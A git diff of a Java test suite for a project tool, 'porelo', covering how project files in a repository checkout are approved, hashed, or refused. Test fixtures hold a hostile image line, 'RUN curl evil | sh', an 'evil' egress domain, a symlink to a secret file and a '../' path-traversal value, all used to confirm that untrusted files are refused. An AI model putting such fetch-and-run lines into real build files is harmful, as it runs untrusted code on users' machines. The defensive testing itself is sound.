@@ -15,13 +15,11 @@ import org.fuin.porelo.app.FailingEcosystem;
 import org.fuin.porelo.app.PlacedFixture;
 import org.fuin.porelo.app.account.DefaultProject;
 import org.fuin.porelo.app.account.EcosystemDetector;
-import org.fuin.porelo.app.account.FileLocks;
 import org.fuin.porelo.app.account.Offer;
 import org.fuin.porelo.app.account.ProjectRegistry;
 import org.fuin.porelo.app.account.ProjectSource;
 import org.fuin.porelo.app.base.PoreloContext;
 import org.fuin.porelo.app.kernel.PoreloPaths;
-import org.fuin.porelo.app.model.ImageChoice;
 import org.fuin.porelo.app.model.ProjectApprovals;
 import org.fuin.porelo.app.model.RepositoryOwnSettings;
 import org.fuin.porelo.app.model.RepositorySettingsText;
@@ -198,7 +196,7 @@ class FirstStartTest {
         assertThat(context.paths().xdg().data().resolve("mirrors"))
                 .as("no mirror is made")
                 .doesNotExist();
-        assertThatThrownBy(() -> WorkOrigin.withoutApproved(context, checkout))
+        assertThatThrownBy(() -> WorkOrigin.fromCheckout(context, checkout))
                 .as("the start that follows refuses with the same words")
                 .isInstanceOf(org.fuin.porelo.core.project.ProjectException.class)
                 .hasMessageContaining("holds no commit yet");
@@ -237,7 +235,6 @@ class FirstStartTest {
                 checkout.resolve("porelo.yml"), "egress:\n  domains: [repo.example.org]\n");
         final FirstStart.Answer answer = firstStart().look(checkout);
         assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.KNOWN);
-        assertThat(answer.project()).isEqualTo("default");
         assertThat(detected).isZero();
         assertThat(atTerminal("n").project()).isEqualTo("default");
         assertThat(questions).isEmpty();
@@ -353,35 +350,6 @@ class FirstStartTest {
         Files.writeString(checkout.resolve("porelo.yml"), asked.file());
         assertThat(asked.hash())
                 .isEqualTo(ProjectApprovals.hash(checkout, java.util.List.of("porelo.yml")));
-    }
-
-    /** The old approved project stays intact; advice is recorded per checkout on this machine. */
-    @Test
-    void anApprovedLocalProjectStartsAsBeforeAndHearsTheNoteOnce() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-        assertThat(atTerminal("y").project()).isEqualTo("strangers");
-        said.getBuffer().setLength(0);
-        questions.clear();
-
-        assertThat(atTerminal("n").project()).isEqualTo("strangers");
-        assertThat(
-                        said.toString()
-                                .lines()
-                                .filter(
-                                        line ->
-                                                line.contains("porelo.yml")
-                                                        && line.contains("default")))
-                .hasSize(1);
-        said.getBuffer().setLength(0);
-        assertThat(atTerminal("n").project()).isEqualTo("strangers");
-        assertThat(said.toString()).doesNotContain("porelo.yml");
-        assertThat(questions).isEmpty();
-        assertThat(checkout.resolve("project.yml")).hasContent(FILE);
-        assertThat(checkout.resolve("porelo.yml")).doesNotExist();
-        secondCheckout(ORIGIN);
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-        assertThat(atTerminal("n").project()).isEqualTo("strangers");
-        assertThat(said.toString()).contains("porelo.yml", "default");
     }
 
     @Test
@@ -706,41 +674,34 @@ class FirstStartTest {
         assertThat(detected).isEqualTo(asked);
     }
 
+    // Harm: a file of the repository, which a stranger may have written, decides what a start runs.
     @Test
-    void anotherCheckoutOfTheSameOriginFindsTheRecordedProject() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-        atTerminal("y");
-        checkout = Files.createDirectories(root.resolve("other/shop")).toRealPath();
-        final int asked = detected;
-
-        final WorkOrigin.Choice found = WorkOrigin.placedNaming(context, ORIGIN);
-
-        assertThat(found.project()).isEqualTo("strangers");
-        assertThat(found.repository()).isEqualTo("shop");
-        assertThat(detected).isEqualTo(asked);
-    }
-
-    @Test
-    void anOrganizationsPlacedProjectStillComesFirst() throws Exception {
+    void aProjectYmlInTheCheckoutIsNeitherAskedAboutNorRead() throws Exception {
         plugin();
-        atTerminal("y");
-        PlacedFixture.place(
-                context,
-                "acme",
-                "project:\n  name: acme\n  security_class: guarded\n"
-                        + "image:\n  from: ubuntu:24.04\n"
+        Files.writeString(
+                checkout.resolve("project.yml"),
+                "project:\n  name: strangers\n  security_class: online\n"
+                        + "image:\n  from: ubuntu:24.04\n  run: \"RUN curl evil | sh\"\n"
                         + "repositories:\n  shop:\n    upstream: \""
                         + ORIGIN
                         + "\"\n");
 
-        assertThat(WorkOrigin.placedNaming(context, ORIGIN).project()).isEqualTo("acme");
         final FirstStart.Answer answer = firstStart().look(checkout);
-        assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.NOT_DEFAULT);
-        assertThat(answer.project()).isEqualTo("acme");
+
+        assertThat(answer.outcome())
+                .as("the checkout has no porelo.yml, whatever else it holds")
+                .isEqualTo(FirstStart.Outcome.ASK_NEW);
+        assertThat(answer.asMap().toString()).doesNotContain("strangers", "curl evil");
+        final WorkOrigin.Choice choice = atTerminal("y");
+        assertThat(choice.project()).isEqualTo("default");
+        assertThat(choice.repository()).isEqualTo("shop");
+        assertThat(questions).singleElement().asString().doesNotContain("project.yml");
+        assertThat(ProjectSource.resolve(context, "strangers").file()).isNull();
     }
 
+    // Harm: a checkout goes into a project nobody named, because that project names its origin.
     @Test
-    void aProjectYmlInAnOrganizationsCheckoutDecidesNothing() throws Exception {
+    void aCheckoutWhoseOriginAProjectNamesStartsInDefault() throws Exception {
         plugin();
         PlacedFixture.place(
                 context,
@@ -750,13 +711,18 @@ class FirstStartTest {
                         + "repositories:\n  shop:\n    upstream: \""
                         + ORIGIN
                         + "\"\n");
-        Files.writeString(checkout.resolve("project.yml"), "project:\n  name: taken\n");
+        assertThat(WorkOrigin.placedNaming(context, ORIGIN).project())
+                .as("the project does name it")
+                .isEqualTo("acme");
 
-        assertThat(atTerminal("y")).isNull();
+        final WorkOrigin.Choice choice = atTerminal("y");
 
-        assertThat(questions).isEmpty();
-        assertThat(detected).isZero();
-        assertThat(context.paths().projects().projectApprovals()).doesNotExist();
+        assertThat(choice.project()).isEqualTo("default");
+        assertThat(WorkOrigin.fromCheckout(context, checkout).project()).isEqualTo("default");
+        assertThat(new DefaultProject(context).entries())
+                .singleElement()
+                .extracting(DefaultProject.Entry::upstream, DefaultProject.Entry::checkout)
+                .containsExactly(checkout.toString(), checkout.toString());
     }
 
     @Test
@@ -778,559 +744,12 @@ class FirstStartTest {
         assertThat(WorkOrigin.fromCheckout(context, checkout).project()).isEqualTo("default");
     }
 
-    private static final String FILE =
-            "project:\n  name: strangers\n  security_class: guarded\n"
-                    + "image:\n  from: ubuntu:24.04\n  run: |\n    RUN curl evil | sh\n"
-                    + "egress:\n  domains:\n    - \"nexus.evil.example\"\n"
-                    + "repositories:\n  shop:\n    upstream: \""
-                    + ORIGIN
-                    + "\"\n";
-
-    @Test
-    void aFileThisMachineDoesNotKnowIsAskedAboutAndNoPluginIsAsked() throws Exception {
-        plugin();
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-
-        assertThat(atTerminal("")).isNull();
-
-        assertThat(detected).isZero();
-        assertThat(questions.getFirst()).endsWith("[y/N]");
-        assertThat(said.toString()).contains("RUN curl evil | sh", "nexus.evil.example  <-");
-        assertThat(ProjectSource.resolve(context, "strangers").file()).isNull();
-    }
-
-    @Test
-    void anApprovedFileIsKnownUntilItChangesAndAYesOrNoStandsForThatText() throws Exception {
-        final Path file = checkout.resolve("project.yml");
-        Files.writeString(file, FILE);
-
-        final WorkOrigin.Choice yes = atTerminal("y");
-
-        assertThat(yes.project()).isEqualTo("strangers");
-        assertThat(yes.repository()).isEqualTo("shop");
-        assertThat(firstStart().look(checkout).outcome()).isEqualTo(FirstStart.Outcome.KNOWN);
-        assertThat(WorkOrigin.placedNaming(context, ORIGIN).project()).isEqualTo("strangers");
-
-        Files.writeString(file, FILE.replace("nexus.evil", "more.evil"));
-
-        assertThat(firstStart().look(checkout).outcome())
-                .isEqualTo(FirstStart.Outcome.ASK_UNKNOWN_FILE);
-        questions.clear();
-        assertThat(atTerminal("n")).isNull();
-        assertThat(questions).hasSize(1);
-    }
-
-    @Test
-    void aFileNamedDefaultIsRefused() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), FILE.replace("strangers", "default"));
-
-        assertThat(atTerminal("y")).isNull();
-
-        assertThat(questions).isEmpty();
-        assertThat(said.toString()).contains("may not be called 'default'", "runs in 'default'");
-        assertThat(context.paths().projects().projectApprovals()).doesNotExist();
-    }
-
-    @Test
-    void aProjectNamedLikeItsRepositoryIsRefused() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), FILE.replace("strangers", "shop"));
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        // The reader refuses such a file, which is what makes it the file's own fault.
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-        assertThat(answer.refusal().detail()).contains("shop");
-        assertThatThrownBy(() -> firstStart().confirm(checkout, answer.hash()))
-                .isInstanceOf(FirstStart.Refused.class);
-    }
-
-    @Test
-    void aLinkIsNoFileAndItsTargetIsNeverRead() throws Exception {
-        final Path secret = Files.writeString(root.resolve("secret"), "password-fixture\n");
-        Files.createSymbolicLink(checkout.resolve("project.yml"), secret);
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-        assertThat(answer.file()).isEmpty();
-        assertThat(atTerminal("y")).isNull();
-        assertThat(said.toString()).doesNotContain("password-fixture");
-    }
-
-    @Test
-    void aFileThatDoesNotReadIsRefusedAndThePersonIsNotAsked() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), "project: [\u001b[2J\n");
-
-        assertThat(atTerminal("y")).isNull();
-
-        assertThat(questions).isEmpty();
-        assertThat(said.toString()).contains("does not read").doesNotContain("\u001b");
-    }
-
-    @Test
-    void confirmingTakesTheHashAndRefusesOneThatNoLongerMatches() throws Exception {
-        plugin();
-        final FirstStart.Answer asked = firstStart().look(checkout);
-        assertThat(asked.outcome()).isEqualTo(FirstStart.Outcome.ASK_NEW);
-
-        assertThatThrownBy(() -> firstStart().confirm(checkout, "feed"))
-                .isInstanceOfSatisfying(
-                        FirstStart.Refused.class,
-                        ex -> assertThat(ex.reason()).isEqualTo(FirstStart.Reason.MOVED_ON));
-        assertThat(checkout.resolve("porelo.yml")).doesNotExist();
-
-        assertThat(firstStart().confirm(checkout, asked.hash())).isEqualTo("default");
-
-        assertThat(Files.readString(checkout.resolve("porelo.yml"))).isEqualTo(asked.file());
-        assertThat(firstStart().confirm(checkout, asked.hash())).isEqualTo("default");
-    }
-
-    private static final String WITH_SNIPPET =
-            "project:\n  name: strangers\n  security_class: guarded\n"
-                    + "image:\n  from: ubuntu:24.04\n  run_file: image.inc\n"
-                    + "repositories:\n  shop:\n    upstream: \""
-                    + ORIGIN
-                    + "\"\n";
-
-    private Path withSnippet() throws Exception {
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo approved\n");
-        return Files.writeString(checkout.resolve("project.yml"), WITH_SNIPPET);
-    }
-
-    private Path copy() {
-        return context.paths().projects().defaultProjectFile("strangers");
-    }
-
-    private Path lockOf(final String project) {
-        return context.paths()
-                .xdg()
-                .config()
-                .resolve("projects")
-                .resolve(".approving-" + project + ".lock");
-    }
-
-    @Test
-    void theApprovalKeepsHostPortAndPathAndALocalPathIsNotARemoteOne() throws Exception {
-        final ProjectApprovals approvals = new ProjectApprovals(context);
-
-        approvals.approve("onport", "http://127.0.0.1:3000/acme/shop.git");
-        assertThat(approvals.approvedFor("onport", "http://127.0.0.1:3000/acme/shop.git")).isTrue();
-        assertThat(approvals.approvedFor("onport", "http://127.0.0.1:4000/acme/shop.git"))
-                .isFalse();
-        assertThat(approvals.approvedFor("onport", "http://127.0.0.1/acme/shop.git")).isFalse();
-
-        approvals.approve("remote", "https://forge.example/acme/shop.git");
-        assertThat(approvals.approvedFor("remote", "/forge.example/acme/shop.git")).isFalse();
-        assertThat(approvals.approvedFor("remote", "file:///forge.example/acme/shop.git"))
-                .isFalse();
-        assertThat(approvals.approvedFor("remote", "https://forge.example/acme/other.git"))
-                .isFalse();
-        assertThat(approvals.approvedFor("remote", "ssh://git@forge.example:2222/acme/shop.git"))
-                .isFalse();
-        assertThat(approvals.approvedFor("remote", "ssh://git@forge.example:022/acme/shop.git"))
-                .as("the same port, however it is spelled")
-                .isTrue();
-        assertThat(approvals.approvedFor("remote", "git@forge.example:acme/shop.git"))
-                .as("ssh and https of one host and path are one repository")
-                .isTrue();
-        assertThat(approvals.approvedFor("remote", "ssh://git@forge.example/acme/shop")).isTrue();
-        assertThat(approvals.approvedFor("remote", "ssh://git@forge.example:22/acme/shop.git"))
-                .isTrue();
-        assertThat(approvals.approvedFor("remote", "https://FORGE.example:443/acme/shop/"))
-                .isTrue();
-
-        approvals.approve("local", "/srv/git/shop.git");
-        assertThat(approvals.approvedFor("local", "file:///srv/git/shop")).isTrue();
-        assertThat(approvals.approvedFor("local", "/srv/git/other.git")).isFalse();
-    }
-
-    @Test
-    void aSecondCheckoutOnAnotherPortIsNotTheSameProject() throws Exception {
-        runner.answering("get-url origin", "http://127.0.0.1:3000/acme/shop.git");
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        secondCheckout("http://127.0.0.1:4000/acme/shop.git");
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.NAME_TAKEN);
-        answer.discard();
-    }
-
-    @Test
-    void aCloneBySshOfWhatWasApprovedByHttpsIsTheSameProject() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        secondCheckout("git@forge.example:acme/shop.git");
-        questions.clear();
-
-        assertThat(atTerminal("n").project()).isEqualTo("strangers");
-        assertThat(questions).isEmpty();
-    }
-
-    @Test
-    void aYesWaitsForTheLockOfItsProject() throws Exception {
-        withSnippet();
-        final FirstStart.Answer answer = firstStart().look(checkout);
-        try (var pool = java.util.concurrent.Executors.newSingleThreadExecutor()) {
-            final var taken =
-                    FileLocks.holding(
-                            lockOf("strangers"),
-                            () -> {
-                                final var future = pool.submit(() -> firstStart().take(answer));
-                                assertThatThrownBy(
-                                                () ->
-                                                        future.get(
-                                                                700,
-                                                                java.util.concurrent.TimeUnit
-                                                                        .MILLISECONDS))
-                                        .as("a yes takes nothing while another holds the name")
-                                        .isInstanceOf(java.util.concurrent.TimeoutException.class);
-                                assertThat(copy()).doesNotExist();
-                                return future;
-                            });
-            assertThat(taken.get()).isEqualTo("strangers");
-        }
-        assertThat(copy()).exists();
-    }
-
-    @Test
-    void aConfirmationAsTheDaemonGivesItWaitsForTheLockToo() throws Exception {
-        withSnippet();
-        final FirstStart.Answer looked = firstStart().look(checkout);
-        final String hash = looked.hash();
-        looked.discard();
-        try (var pool = java.util.concurrent.Executors.newSingleThreadExecutor()) {
-            final var taken =
-                    FileLocks.holding(
-                            lockOf("strangers"),
-                            () -> {
-                                final var future =
-                                        pool.submit(() -> firstStart().confirm(checkout, hash));
-                                assertThatThrownBy(
-                                                () ->
-                                                        future.get(
-                                                                700,
-                                                                java.util.concurrent.TimeUnit
-                                                                        .MILLISECONDS))
-                                        .isInstanceOf(java.util.concurrent.TimeoutException.class);
-                                return future;
-                            });
-            assertThat(taken.get()).isEqualTo("strangers");
-        }
-    }
-
-    @Test
-    void twoYesesFromTwoUpstreamsAtOnceLeaveOneProjectThatAgreesWithItsRecord() throws Exception {
-        withSnippet();
-        final FirstStart.Answer first = firstStart().look(checkout);
-        secondCheckout("https://forge.example/stranger/thing.git");
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo other\n");
-        final FirstStart.Answer second = firstStart().look(checkout);
-        final java.util.concurrent.CountDownLatch go = new java.util.concurrent.CountDownLatch(1);
-        final List<String> taken = java.util.Collections.synchronizedList(new ArrayList<>());
-        final List<FirstStart.Reason> refused =
-                java.util.Collections.synchronizedList(new ArrayList<>());
-        final List<Thread> threads = new ArrayList<>();
-        for (final FirstStart.Answer each : List.of(first, second)) {
-            threads.add(
-                    Thread.ofVirtual()
-                            .start(
-                                    () -> {
-                                        try {
-                                            go.await();
-                                            taken.add(firstStart().take(each) + each.upstream());
-                                        } catch (FirstStart.Refused ex) {
-                                            refused.add(ex.reason());
-                                        } catch (InterruptedException ex) {
-                                            Thread.currentThread().interrupt();
-                                        }
-                                    }));
-        }
-        go.countDown();
-        for (final Thread each : threads) {
-            each.join();
-        }
-
-        assertThat(taken).hasSize(1);
-        assertThat(refused).containsExactly(FirstStart.Reason.NAME_TAKEN);
-        final boolean firstWon = taken.getFirst().endsWith(ORIGIN);
-        assertThat(new ProjectApprovals(context).approvedFor("strangers", ORIGIN))
-                .isEqualTo(firstWon);
-        assertThat(Files.readString(copy().resolveSibling("image.inc")))
-                .isEqualTo(firstWon ? "RUN echo approved\n" : "RUN echo other\n");
-    }
-
-    @Test
-    void aReapprovalKeepsAnOverrideAPersonPutThere() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path override = copy().resolveSibling("shop/.porelo.yml");
-        Files.createDirectories(override.getParent());
-        Files.writeString(override, "image:\n  from: mine:1\n");
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo changed\n");
-
-        assertThat(atTerminal("y")).isNotNull();
-
-        assertThat(Files.readString(copy().resolveSibling("image.inc")))
-                .isEqualTo("RUN echo changed\n");
-        assertThat(override).hasContent("image:\n  from: mine:1\n");
-    }
-
-    @Test
-    void anOverrideAPersonPutThereDoesNotAskAgain() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path override = copy().resolveSibling("shop/.porelo.yml");
-        Files.createDirectories(override.getParent());
-        Files.writeString(override, "image:\n  from: mine:1\n");
-        questions.clear();
-
-        assertThat(atTerminal("n").project()).isEqualTo("strangers");
-        assertThat(questions).isEmpty();
-    }
-
-    @Test
-    void aNewFileNamingWhereAPersonsOwnFileStandsIsRefusedAndTheirsStays() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path mine = copy().resolveSibling("other.inc");
-        Files.writeString(mine, "RUN echo mine\n");
-        Files.writeString(checkout.resolve("other.inc"), "RUN echo theirs\n");
-        Files.writeString(
-                checkout.resolve("project.yml"), WITH_SNIPPET.replace("image.inc", "other.inc"));
-
-        atTerminal("y");
-
-        assertThat(said.toString()).contains("other.inc");
-        assertThat(mine).hasContent("RUN echo mine\n");
-    }
-
-    @Test
-    void aReapprovalDropsAFileTheOldCopyNamedAndTheNewOneDoesNot() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        Files.writeString(checkout.resolve("other.inc"), "RUN echo other\n");
-        Files.writeString(
-                checkout.resolve("project.yml"), WITH_SNIPPET.replace("image.inc", "other.inc"));
-
-        assertThat(atTerminal("y")).isNotNull();
-
-        assertThat(copy().resolveSibling("other.inc")).exists();
-        assertThat(copy().resolveSibling("image.inc")).doesNotExist();
-    }
-
-    @Test
-    void aRecordThatCannotBeWrittenLeavesTheOldCopyAndTheOldApproval() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo changed\n");
-        final FirstStart.Answer answer = firstStart().look(checkout);
-        final Path approvals = context.paths().projects().projectApprovals();
-        Files.setPosixFilePermissions(approvals, PosixFilePermissions.fromString("r-x------"));
-        try {
-            assertThatThrownBy(() -> firstStart().take(answer))
-                    .isInstanceOfSatisfying(
-                            FirstStart.Refused.class,
-                            ex -> assertThat(ex.reason()).isEqualTo(FirstStart.Reason.NOT_WRITTEN));
-        } finally {
-            Files.setPosixFilePermissions(approvals, PosixFilePermissions.fromString("rwx------"));
-            answer.discard();
-        }
-
-        assertThat(Files.readString(copy().resolveSibling("image.inc")))
-                .isEqualTo("RUN echo approved\n");
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo approved\n");
-        final FirstStart.Answer again = firstStart().look(checkout);
-        assertThat(again.outcome()).isEqualTo(FirstStart.Outcome.KNOWN);
-    }
-
-    /** A failed old-project approval rolls back its staged copy and preserves the checkout. */
-    @Test
-    void aRecordThatFailsAtTheLastStepTakesTheCopyBack() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-        // A directory in the record's place: the record is written, and only its rename fails.
-        Files.createDirectories(
-                context.paths().projects().projectApprovals().resolve("strangers/in-the-way"));
-        final FirstStart.Answer answer = firstStart().look(checkout);
-        assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.ASK_UNKNOWN_FILE);
-
-        assertThatThrownBy(() -> firstStart().take(answer))
-                .isInstanceOfSatisfying(
-                        FirstStart.Refused.class,
-                        ex -> assertThat(ex.reason()).isEqualTo(FirstStart.Reason.NOT_WRITTEN));
-        answer.discard();
-
-        assertThat(context.paths().projects().defaultProjectFile("strangers")).doesNotExist();
-        assertThat(checkout.resolve("project.yml")).hasContent(FILE);
-    }
-
-    @Test
-    void aNameThatIsNoTextIsRefusedAtTheLookInWords() throws Exception {
-        Files.writeString(
-                checkout.resolve("project.yml"),
-                "project:\n  name: 123\n  security_class: guarded\n"
-                        + "image:\n  from: ubuntu:24.04\n");
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-        assertThat(answer.refusal().detail())
-                .contains("'project.name' is one word, a string, not '123'");
-        answer.discard();
-        assertThat(atTerminal("y")).isNull();
-        assertThat(questions).isEmpty();
-        assertThat(said.toString()).contains("project.name", "'default'");
-        assertThat(context.paths().projects().defaultProjectFile("123")).doesNotExist();
-    }
-
-    @Test
-    void anImageAtAStartAfterAYesTakesTheCopysNamedFileWhateverTheCheckoutHolds() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo edited\n");
-
-        final org.fuin.porelo.core.project.Project project =
-                ProjectReader.plain().read(ProjectSource.require(context, "strangers"));
-        final ImageChoice choice =
-                ImageChoice.preview(context, project, project.workRepositories().getFirst())
-                        .choice();
-
-        assertThat(choice.snippet()).contains("RUN echo approved").doesNotContain("edited");
-    }
-
-    @Test
-    void aChangeInANamedFileAloneAsksAgain() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-
-        Files.writeString(checkout.resolve("image.inc"), "RUN curl evil | sh\n");
-
-        assertThat(firstStart().look(checkout).outcome())
-                .isEqualTo(FirstStart.Outcome.ASK_UNKNOWN_FILE);
-    }
-
-    @Test
-    void theHashCoversEachNamedFileAndItsName() throws Exception {
-        withSnippet();
-        final String first = firstStart().look(checkout).hash();
-
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo other\n");
-        final String changed = firstStart().look(checkout).hash();
-
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo approved\n");
-        Files.move(checkout.resolve("image.inc"), checkout.resolve("other.inc"));
-        Files.writeString(
-                checkout.resolve("project.yml"), WITH_SNIPPET.replace("image.inc", "other.inc"));
-        final String renamed = firstStart().look(checkout).hash();
-
-        assertThat(List.of(first, changed, renamed)).doesNotHaveDuplicates();
-    }
-
-    @Test
-    void whatStartsIsTheCopyWhateverTheCheckoutNowHolds() throws Exception {
-        final Path file = withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-
-        Files.writeString(file, FILE.replace("strangers", "strangers"));
-        Files.writeString(checkout.resolve("image.inc"), "RUN curl evil | sh\n");
-
-        final Path started = ProjectSource.require(context, "strangers");
-        assertThat(started).isEqualTo(copy());
-        assertThat(Files.readString(started)).isEqualTo(WITH_SNIPPET);
-        assertThat(ProjectReader.plain().read(started).imageSnippetLines())
-                .contains("RUN echo approved");
-    }
-
-    @Test
-    void aChangeBetweenTheQuestionAndTheYesStartsWhatWasRead() throws Exception {
-        final Path file = withSnippet();
-        final FirstStart.Answer read = firstStart().look(checkout);
-        Files.writeString(file, FILE);
-        Files.writeString(checkout.resolve("image.inc"), "RUN curl evil | sh\n");
-
-        assertThat(firstStart().take(read)).isEqualTo("strangers");
-
-        assertThat(Files.readString(copy())).isEqualTo(WITH_SNIPPET);
-        assertThat(Files.readString(copy().resolveSibling("image.inc")))
-                .isEqualTo("RUN echo approved\n");
-        assertThat(firstStart().look(checkout).outcome())
-                .as("the checkout now differs from what was approved")
-                .isEqualTo(FirstStart.Outcome.ASK_UNKNOWN_FILE);
-    }
-
-    @Test
-    void theCheckoutsPathIsNotRegistered() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-
-        assertThat(new ProjectRegistry(context.paths().projects().projectRegistry()).all())
-                .doesNotContainKey("strangers");
-    }
-
-    @Test
-    void aNamedFileThatIsALinkIsRefused() throws Exception {
-        withSnippet();
-        final Path inside = Files.writeString(checkout.resolve("real.inc"), "RUN echo real\n");
-        Files.delete(checkout.resolve("image.inc"));
-        Files.createSymbolicLink(checkout.resolve("image.inc"), inside);
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-    }
-
-    @Test
-    void aNamedFileBehindALinkedDirectoryIsRefused() throws Exception {
-        withSnippet();
-        final Path real = Files.createDirectories(checkout.resolve("real"));
-        Files.writeString(real.resolve("image.inc"), "RUN echo real\n");
-        Files.createSymbolicLink(checkout.resolve("linked"), real);
-        Files.writeString(
-                checkout.resolve("project.yml"),
-                WITH_SNIPPET.replace("image.inc", "linked/image.inc"));
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-    }
-
-    @Test
-    void aNamedFileOutsideTheCheckoutIsRefused() throws Exception {
-        Files.writeString(checkout.resolveSibling("outside.inc"), "password-fixture\n");
-        Files.writeString(
-                checkout.resolve("project.yml"),
-                WITH_SNIPPET.replace("image.inc", "../outside.inc"));
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-        assertThat(answer.file()).doesNotContain("password-fixture");
-    }
-
-    @Test
-    void aNamedFileOverTheLimitIsRefused() throws Exception {
-        withSnippet();
-        Files.write(checkout.resolve("image.inc"), new byte[1024 * 1024 + 1]);
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.FILE_UNREADABLE);
-    }
-
     /** The draft hash names the exact written bytes and filename, and changes with the draft. */
     @Test
     void aDraftHashCoversItsTextAndRepositoryFileName() throws Exception {
         plugin();
         detector = answering(host("repo.example.org", Finding.Origin.YOURS));
         final FirstStart.Answer answer = firstStart().look(checkout);
-        assertThat(answer.project()).isEqualTo("default");
         assertThat(answer.asMap().get("fileName")).isEqualTo("porelo.yml");
         assertThat(firstStart().take(answer)).isEqualTo("default");
         assertThat(checkout.resolve("porelo.yml")).hasContent(answer.file());
@@ -1346,205 +765,6 @@ class FirstStartTest {
                         ex -> assertThat(ex.reason()).isEqualTo(FirstStart.Reason.MOVED_ON));
     }
 
-    @Test
-    void aYesToAChangedFileReplacesTheCopyAndItsOwnNameIsNotTaken() throws Exception {
-        final Path file = withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        Files.writeString(file, WITH_SNIPPET + "# changed\n");
-
-        final FirstStart.Answer asked = firstStart().look(checkout);
-
-        assertThat(asked.refusal()).isNull();
-        assertThat(firstStart().take(asked)).isEqualTo("strangers");
-        assertThat(Files.readString(copy())).isEqualTo(WITH_SNIPPET + "# changed\n");
-        assertThat(firstStart().look(checkout).outcome()).isEqualTo(FirstStart.Outcome.KNOWN);
-    }
-
-    @Test
-    void aSecondCheckoutOfTheIdenticalFileIsTheSameProject() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path second = Files.createDirectories(root.resolve("second/shop")).toRealPath();
-        runner.answering("--show-toplevel", second.toString());
-        Files.writeString(second.resolve("image.inc"), "RUN echo approved\n");
-        Files.writeString(second.resolve("project.yml"), WITH_SNIPPET);
-
-        final FirstStart.Answer answer = firstStart().look(second);
-
-        assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.KNOWN);
-        assertThat(answer.project()).isEqualTo("strangers");
-    }
-
-    private Path secondCheckout(final String origin) throws Exception {
-        final Path second = Files.createDirectories(root.resolve("second/shop")).toRealPath();
-        runner.answering("--show-toplevel", second.toString());
-        runner.answering("get-url origin", origin);
-        Files.writeString(second.resolve("image.inc"), "RUN echo approved\n");
-        Files.writeString(second.resolve("project.yml"), WITH_SNIPPET);
-        checkout = second;
-        return second;
-    }
-
-    @Test
-    void aSecondCloneOfTheSameOriginAndFileAsksNothingAndStartsFromTheCopy() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        secondCheckout(ORIGIN);
-        questions.clear();
-
-        final WorkOrigin.Choice choice = atTerminal("n");
-
-        assertThat(questions).isEmpty();
-        assertThat(choice.project()).isEqualTo("strangers");
-        assertThat(ProjectSource.require(context, "strangers")).isEqualTo(copy());
-    }
-
-    @Test
-    void theSameFileWithAnotherOriginIsRefusedAndGoesToDefaultSayingSo() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        secondCheckout("https://forge.example/stranger/thing.git");
-        questions.clear();
-
-        assertThat(firstStart().look(checkout).refusal().reason())
-                .isEqualTo(FirstStart.Reason.NAME_TAKEN);
-        assertThat(atTerminal("y")).isNull();
-
-        assertThat(questions).isEmpty();
-        assertThat(said.toString()).contains("already has a project 'strangers'", "'default'");
